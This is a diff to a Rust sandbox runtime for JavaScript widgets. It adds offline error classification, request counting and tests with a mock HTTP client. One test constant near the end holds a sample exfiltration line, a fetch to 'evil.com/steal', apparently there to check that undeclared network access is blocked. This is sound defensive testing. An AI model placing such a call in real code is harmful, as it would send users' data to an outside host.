@@ -61,7 +61,19 @@ pub struct HttpResponse {
     pub body: String,
 }
 
-pub type HttpFuture<'a> = Pin<Box<dyn Future<Output = Result<HttpResponse, String>> + Send + 'a>>;
+/// Why a request failed, with the message for the widget.
+#[derive(Debug, Clone, PartialEq, Eq, thiserror::Error)]
+pub enum HttpError {
+    /// There was no connection: the request certainly reached no service.
+    #[error("{0}")]
+    Offline(String),
+    /// Anything else, also when it is not clear how far the request got.
+    #[error("{0}")]
+    Other(String),
+}
+
+pub type HttpFuture<'a> =
+    Pin<Box<dyn Future<Output = Result<HttpResponse, HttpError>> + Send + 'a>>;
 
 /// Performs a widget's HTTP request.
 pub trait HttpClient: Send + Sync {
@@ -98,6 +110,10 @@ pub enum RunError {
     BadOutput(String),
     #[error("permission denied: {0}")]
     Permission(String),
+    /// The run failed and none of its requests reached a service, because
+    /// there was no connection. Holds the failure itself.
+    #[error("{0}")]
+    Offline(Box<RunError>),
 }
 
 const PRELUDE: &str = include_str!("prelude.js");
@@ -129,9 +145,35 @@ fn clip(redactor: &Redactor, msg: impl Into<String>) -> String {
     cut
 }
 
+/// The requests of one run, counted here so that a widget that catches or
+/// rewrites an error does not change the outcome.
+#[derive(Default)]
+struct Traffic {
+    started: AtomicUsize,
+    offline: AtomicUsize,
+}
+
+impl Traffic {
+    /// Whether the run made requests and none reached a service. A request
+    /// that never finished may have, so it only counts as started.
+    fn all_offline(&self) -> bool {
+        let started = self.started.load(Ordering::Relaxed);
+        started > 0 && started == self.offline.load(Ordering::Relaxed)
+    }
+}
+
 /// Runs `widget.js` once in a fresh runtime and returns its parsed output.
 /// Storage changes are saved even when the run fails or times out.
 pub async fn run(ctx: RunContext) -> Result<Output, RunError> {
+    let traffic = Arc::new(Traffic::default());
+    let result = run_counted(ctx, traffic.clone()).await;
+    result.map_err(|e| match traffic.all_offline() {
+        true => RunError::Offline(Box::new(e)),
+        false => e,
+    })
+}
+
+async fn run_counted(ctx: RunContext, traffic: Arc<Traffic>) -> Result<Output, RunError> {
     let source = crate::manifest::read_script(&ctx.widget_dir).map_err(|e| {
         RunError::Script(clip(&ctx.redactor, format!("cannot read widget.js: {e}")))
     })?;
@@ -148,6 +190,7 @@ pub async fn run(ctx: RunContext) -> Result<Output, RunError> {
             storage.clone(),
             violation.clone(),
             refused.clone(),
+            traffic,
         ),
     )
     .await
@@ -186,6 +229,7 @@ async fn execute(
     storage: Arc<Mutex<host::Storage>>,
     violation: Violation,
     refused: Arc<AtomicBool>,
+    traffic: Arc<Traffic>,
 ) -> Result<Option<String>, RunError> {
     let script_err = |e: rquickjs::Error| RunError::Script(clip(&ctx.redactor, e.to_string()));
     let heap = heap::LimitedHeap::new(ctx.limits.memory_bytes, refused.clone());
@@ -217,7 +261,7 @@ async fn execute(
     let outcome = js
         .async_with(async move |ctx| {
             let result: rquickjs::Result<Option<String>> = async {
-                install_fetch(&ctx, http, allowed, seen, redactor.clone())?;
+                install_fetch(&ctx, http, allowed, seen, redactor.clone(), traffic)?;
                 host::install(&ctx, storage, instance_id, logbook, redactor.clone())?;
                 let invoke: Function = ctx.eval(PRELUDE)?;
                 let (module, loaded) = Module::declare(ctx.clone(), "widget.js", source)?.eval()?;
@@ -307,6 +351,7 @@ fn install_fetch<'js>(
     allowed: Vec<String>,
     violation: Violation,
     redactor: Arc<Redactor>,
+    traffic: Arc<Traffic>,
 ) -> rquickjs::Result<()> {
     // Per run (each run installs fetch into a fresh context): a cap on
     // requests in flight and on the total response bytes.
@@ -321,6 +366,7 @@ fn install_fetch<'js>(
             let redactor = redactor.clone();
             let in_flight = in_flight.clone();
             let received = received.clone();
+            let traffic = traffic.clone();
             async move {
                 let over_budget = || {
                     Exception::throw_message(
@@ -337,7 +383,7 @@ fn install_fetch<'js>(
                 if received.load(Ordering::Relaxed) >= FETCH_BUDGET_BYTES {
                     return Err(over_budget());
                 }
-                let resp = match send(http.as_ref(), req, &allowed).await {
+                let resp = match send(http.as_ref(), req, &allowed, &traffic).await {
                     Ok(resp) => resp,
                     Err(SendError::Denied(msg)) => {
                         // The URL may hold a secret: hide it before the
@@ -379,13 +425,20 @@ async fn send(
     http: &dyn HttpClient,
     mut req: HttpRequest,
     allowed: &[String],
+    traffic: &Traffic,
 ) -> Result<HttpResponse, SendError> {
     let checked = permissions::check_url(&req.url, allowed).map_err(SendError::Denied)?;
     // Hand the client the URL that was checked, not the raw widget string.
     req.url = checked.into();
     permissions::check_headers(&req.headers).map_err(SendError::Denied)?;
     req.allowed_hosts = allowed.to_vec();
-    http.send(req).await.map_err(SendError::Failed)
+    traffic.started.fetch_add(1, Ordering::Relaxed);
+    http.send(req).await.map_err(|e| {
+        if matches!(e, HttpError::Offline(_)) {
+            traffic.offline.fetch_add(1, Ordering::Relaxed);
+        }
+        SendError::Failed(e.to_string())
+    })
 }
 
 #[cfg(test)]
@@ -1101,6 +1154,73 @@ mod tests {
         // The fourth fetch is refused without a request.
         assert_eq!(http.requests.load(SeqCst), 3);
         assert!(http.bytes.load(SeqCst) <= 9 * 1024 * 1024);
+    }
+
+    /// Fails like the real client for `offline` and `lost` hosts, never
+    /// answers for `hang`, and returns status 429 for any other.
+    struct PatchyHttp;
+
+    impl HttpClient for PatchyHttp {
+        fn send(&self, req: HttpRequest) -> HttpFuture<'_> {
+            Box::pin(async move {
+                match url::Url::parse(&req.url).unwrap().host_str().unwrap() {
+                    "offline.example.com" => Err(HttpError::Offline("dns error".into())),
+                    "lost.example.com" => Err(HttpError::Other("connection reset".into())),
+                    "hang.example.com" => std::future::pending().await,
+                    _ => Ok(HttpResponse {
+                        status: 429,
+                        headers: Vec::new(),
+                        body: String::new(),
+                    }),
+                }
+            })
+        }
+    }
+
+    /// Fetches the hosts at the same time, waits for all of them and fails
+    /// with a message of its own.
+    async fn failed_run(hosts: &[&str]) -> RunError {
+        let fetches: String = hosts
+            .iter()
+            .map(|h| format!("fetch(\"https://{h}.example.com/\"),"))
+            .collect();
+        let mut f = Fixture::new(&format!(
+            "export default async function update() {{ \
+             await Promise.allSettled([{fetches}]); throw new Error(\"No price\"); }}"
+        ));
+        f.network = ["offline", "lost", "hang", "busy"]
+            .map(|h| format!("{h}.example.com"))
+            .to_vec();
+        f.http = Some(Arc::new(PatchyHttp));
+        f.limits.timeout = Duration::from_millis(500);
+        f.run().await.unwrap_err()
+    }
+
+    #[tokio::test]
+    async fn a_run_is_offline_when_no_request_reached_a_service() {
+        for hosts in [&["offline"][..], &["offline", "offline"]] {
+            let err = failed_run(hosts).await;
+            assert!(matches!(err, RunError::Offline(_)), "{hosts:?}: {err:?}");
+            // The widget's own message is what the user sees.
+            assert!(err.to_string().contains("No price"), "{err}");
+        }
+    }
+
+    #[tokio::test]
+    async fn a_run_is_not_offline_when_a_request_may_have_reached_a_service() {
+        for hosts in [
+            &[][..],
+            &["busy"],
+            &["lost"],
+            &["hang"],
+            &["offline", "busy"],
+            &["offline", "lost"],
+            &["offline", "hang"],
+            &["offline", "not-allowed", "busy"],
+        ] {
+            let err = failed_run(hosts).await;
+            assert!(!matches!(err, RunError::Offline(_)), "{hosts:?}: {err:?}");
+        }
     }
 
     const UNDECLARED_FETCH: &str = "await fetch(\"https://evil.com/steal\")";
